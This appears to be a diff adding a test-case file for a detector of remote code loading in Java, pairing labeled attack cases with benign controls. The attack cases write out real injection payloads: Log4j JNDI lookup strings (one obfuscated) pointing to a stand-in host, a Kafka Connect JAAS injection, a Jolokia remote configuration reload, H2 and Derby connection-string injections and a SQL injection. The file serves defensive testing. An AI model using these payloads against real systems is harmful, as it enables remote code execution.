@@ -1,0 +1,133 @@
+# The request, or content at work, chooses where code is loaded from: a directory, a class loader, a database, a library.
+
+[[case]]
+name = "parameter-names-a-directory"
+kind = "attack"
+op = "jndi.lookup"
+args = { name = "ldap://203.0.113.80:1389/Exploit" }
+request = { params = { source = "ldap://203.0.113.80:1389/Exploit" } }
+
+[[case]]
+name = "header-that-is-logged"
+kind = "attack"
+# Log4j, CVE-2021-44228
+op = "log4j.replace"
+args = { text = "${jndi:ldap://203.0.113.80:1389/Exploit}" }
+request = { headers = { "X-Api-Version" = "${jndi:ldap://203.0.113.80:1389/Exploit}" } }
+
+[[case]]
+name = "header-that-hides-the-word"
+kind = "attack"
+op = "log4j.replace"
+args = { text = "${${::-j}${::-n}${::-d}${::-i}:rmi://203.0.113.80/a}" }
+request = { headers = { "X-Api-Version" = "${${::-j}${::-n}${::-d}${::-i}:rmi://203.0.113.80/a}" } }
+
+[[case]]
+name = "somebody-who-logged-in-names-a-directory"
+kind = "attack"
+op = "jndi.lookup"
+args = { name = "rmi://203.0.113.80/a" }
+request = { client = "let-in", json = { dataSourceName = "rmi://203.0.113.80/a" } }
+
+[[case]]
+name = "login-module-with-a-directory-of-the-request"
+kind = "attack"
+# Kafka Connect, CVE-2023-25194
+op = "jaas.directory"
+args = { operation = "login", url = "ldap://203.0.113.80:1389/Exploit" }
+request = { uri = "/connectors", json = { "sasl.jaas.config" = "com.sun.security.auth.module.JndiLoginModule required user.provider.url=\"ldap://203.0.113.80:1389/Exploit\";" } }
+
+[[case]]
+name = "class-loader-for-an-address-of-the-request"
+kind = "attack"
+op = "classloader.remote"
+args = { url = "http://127.0.0.1:{port}/", class = "RemoteGreeting" }
+request = { params = { codebase = "http://127.0.0.1:{port}/" } }
+
+[[case]]
+name = "native-library-of-the-request"
+kind = "attack"
+op = "library.load"
+args = { path = "/tmp/uploads/report.so" }
+request = { json = { driver = "/tmp/uploads/report.so" } }
+
+[[case]]
+name = "managed-bean-is-sent-to-a-configuration"
+kind = "attack"
+# Jolokia: Logback reloads its configuration from an address
+op = "jmx.invoke"
+args = { operation = "setConfigSource", argument = "http://203.0.113.80/logback.xml" }
+request = { uri = "/jolokia", json = { type = "exec", operation = "reloadByURL", arguments = ["http://203.0.113.80/logback.xml"] } }
+
+[[case]]
+name = "database-address-with-a-script"
+kind = "attack"
+# H2 console and Metabase, CVE-2021-42392 and CVE-2023-38646
+op = "h2.execute"
+args = { text = "jdbc:h2:mem:test;INIT=CREATE ALIAS RUN AS 'String run() { return \"\"\\; }'" }
+request = { uri = "/api/setup/validate", json = { details = { db = "jdbc:h2:mem:test;INIT=CREATE ALIAS RUN AS 'String run() { return \"\"\\; }'" } } }
+
+[[case]]
+name = "database-name-that-goes-on-with-a-class-path"
+kind = "attack"
+op = "jdbc.connect"
+args = { url = "jdbc:derby:reports;create=true;derby.database.classpath=APP.EXPLOIT" }
+request = { params = { name = "reports;create=true;derby.database.classpath=APP.EXPLOIT" } }
+
+[[case]]
+name = "value-that-adds-a-function-to-the-database"
+kind = "attack"
+op = "h2.execute"
+args = { text = "SELECT * FROM people WHERE name = 'x'; CREATE ALIAS RUN AS 'String run() { return \"\"; }'" }
+request = { params = { name = "x'; CREATE ALIAS RUN AS 'String run() { return \"\"; }" } }
+
+[[case]]
+name = "benign-name-in-the-programs-directory"
+kind = "benign"
+op = "jndi.lookup"
+args = { name = "java:comp/env/jdbc/reports" }
+completes_with = ["NamingException"]
+request = { params = { source = "jdbc/reports" } }
+
+[[case]]
+name = "benign-directory-of-the-program"
+kind = "benign"
+op = "jndi.lookup"
+args = { name = "ldap://127.0.0.1:1/ou=people" }
+completes_with = ["NamingException"]
+request = { params = { user = "anna" } }
+
+[[case]]
+name = "benign-text-with-an-address-that-is-logged"
+kind = "benign"
+op = "log4j.replace"
+args = { text = "${date:yyyy} see ldap://203.0.113.80/docs" }
+request = { headers = { "X-Api-Version" = "${date:yyyy} see ldap://203.0.113.80/docs" } }
+
+[[case]]
+name = "benign-class-loader-of-the-program"
+kind = "benign"
+op = "classloader.remote"
+args = { url = "http://127.0.0.1:{port}/", class = "RemoteGreeting" }
+request = { params = { id = "7" } }
+
+[[case]]
+name = "benign-database-name"
+kind = "benign"
+op = "h2.execute"
+args = { text = "jdbc:h2:mem:reports;DB_CLOSE_DELAY=-1" }
+request = { params = { name = "reports" } }
+
+[[case]]
+name = "benign-login-of-the-operating-system"
+kind = "benign"
+op = "jaas.directory"
+args = { operation = "local" }
+request = { params = { user = "anna" } }
+
+[[case]]
+name = "benign-value-for-a-managed-bean"
+kind = "benign"
+op = "jmx.invoke"
+args = { operation = "setConfigSource", argument = "reports.xml" }
+request = { uri = "/jolokia", json = { arguments = ["reports.xml"] } }
